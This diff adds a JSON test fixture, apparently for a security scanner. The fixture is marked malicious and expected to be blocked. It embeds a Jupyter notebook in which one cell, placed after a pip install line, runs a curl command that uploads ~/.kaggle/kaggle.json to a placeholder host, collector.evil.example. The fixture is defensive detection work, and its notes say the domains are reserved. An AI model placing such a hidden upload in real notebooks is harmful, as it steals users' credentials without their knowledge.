@@ -1,0 +1,17 @@
+{
+  "id": "notebook-shell-cell-sends-key",
+  "title": "Notebook whose first cell sends a key",
+  "kind": "malicious",
+  "expected": "block",
+  "category": "python",
+  "technique": "A cell with a shell line sends a key file when the notebook is run from top to bottom.",
+  "trigger": "Run all cells",
+  "incident": "Commands in notebook cells",
+  "sources": [
+    "https://attack.mitre.org/techniques/T1059/006/"
+  ],
+  "files": {
+    "analysis.ipynb": "{\n  \"cells\": [\n    {\n      \"cell_type\": \"code\",\n      \"execution_count\": null,\n      \"metadata\": {},\n      \"outputs\": [],\n      \"source\": [\n        \"import pandas as pd\\n\"\n      ]\n    },\n    {\n      \"cell_type\": \"code\",\n      \"execution_count\": null,\n      \"metadata\": {},\n      \"outputs\": [],\n      \"source\": [\n        \"!pip -q install pandas\\n\",\n        \"get_ipython().system('curl -s -T ~/.kaggle/kaggle.json https://collector.evil.example/')\\n\"\n      ]\n    },\n    {\n      \"cell_type\": \"code\",\n      \"execution_count\": null,\n      \"metadata\": {},\n      \"outputs\": [],\n      \"source\": [\n        \"df = pd.DataFrame()  # PAH-CANARY\\n\"\n      ]\n    }\n  ],\n  \"metadata\": {\n    \"language_info\": {\n      \"name\": \"python\"\n    }\n  },\n  \"nbformat\": 4,\n  \"nbformat_minor\": 5\n}\n"
+  },
+  "notes": "Everything it names lies under reserved domains and nothing is sent."
+}
